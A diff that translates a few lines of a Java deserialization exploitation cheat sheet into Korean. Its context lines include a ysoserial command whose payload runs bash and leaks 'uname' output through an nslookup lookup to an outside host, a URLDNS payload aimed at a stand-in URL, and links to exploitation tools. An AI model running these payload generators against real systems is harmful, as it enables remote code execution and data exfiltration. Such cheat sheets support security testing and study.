@@ -88,9 +88,9 @@ java -jar ysoserial.jar Jdk7u21 bash -c 'nslookup `uname`.[redacted]' | gzip | b
 * [joaomatosf/JexBoss](https://github.com/joaomatosf/jexboss) - JBoss (and others Java Deserialization Vulnerabilities) verify and EXploitation Tool
 * [pimps/ysoserial-modified](https://github.com/pimps/ysoserial-modified) - A fork of the original ysoserial application
 * [NickstaDB/SerialBrute](https://github.com/NickstaDB/SerialBrute) - Java serialization brute force attack tool
-* [NickstaDB/SerializationDumper](https://github.com/NickstaDB/SerializationDumper) - A tool to dump Java serialization streams in a more human readable form
+* [NickstaDB/SerializationDumper](https://github.com/NickstaDB/SerializationDumper) - Java serialization 스트림을 사람이 읽기 쉬운 형식으로 출력하는 도구입니다.
 * [bishopfox/gadgetprobe](https://labs.bishopfox.com/gadgetprobe) - Exploiting Deserialization to Brute-Force the Remote Classpath
-* [k3idii/Deserek](https://github.com/k3idii/Deserek) - Python code to Serialize and Unserialize java binary serialization format.
+* [k3idii/Deserek](https://github.com/k3idii/Deserek) - Java 바이너리 직렬화 형식으로 데이터를 직렬화하고 역직렬화하는 Python 코드입니다.
 
   ```java
   java -jar ysoserial.jar URLDNS http://xx.yy > yss_base.bin
@@ -132,7 +132,7 @@ Payload generators for the following marshallers are included:
 
 ## JSON Deserialization
 
-Multiple libraries can be used to handle JSON in Java.
+Java에서는 여러 라이브러리를 사용해 JSON 데이터를 처리할 수 있습니다.
 
 * [json-io](https://github.com/GrrrDog/Java-Deserialization-Cheat-Sheet#json-io-json)
 * [Jackson](https://github.com/GrrrDog/Java-Deserialization-Cheat-Sheet#jackson-json)
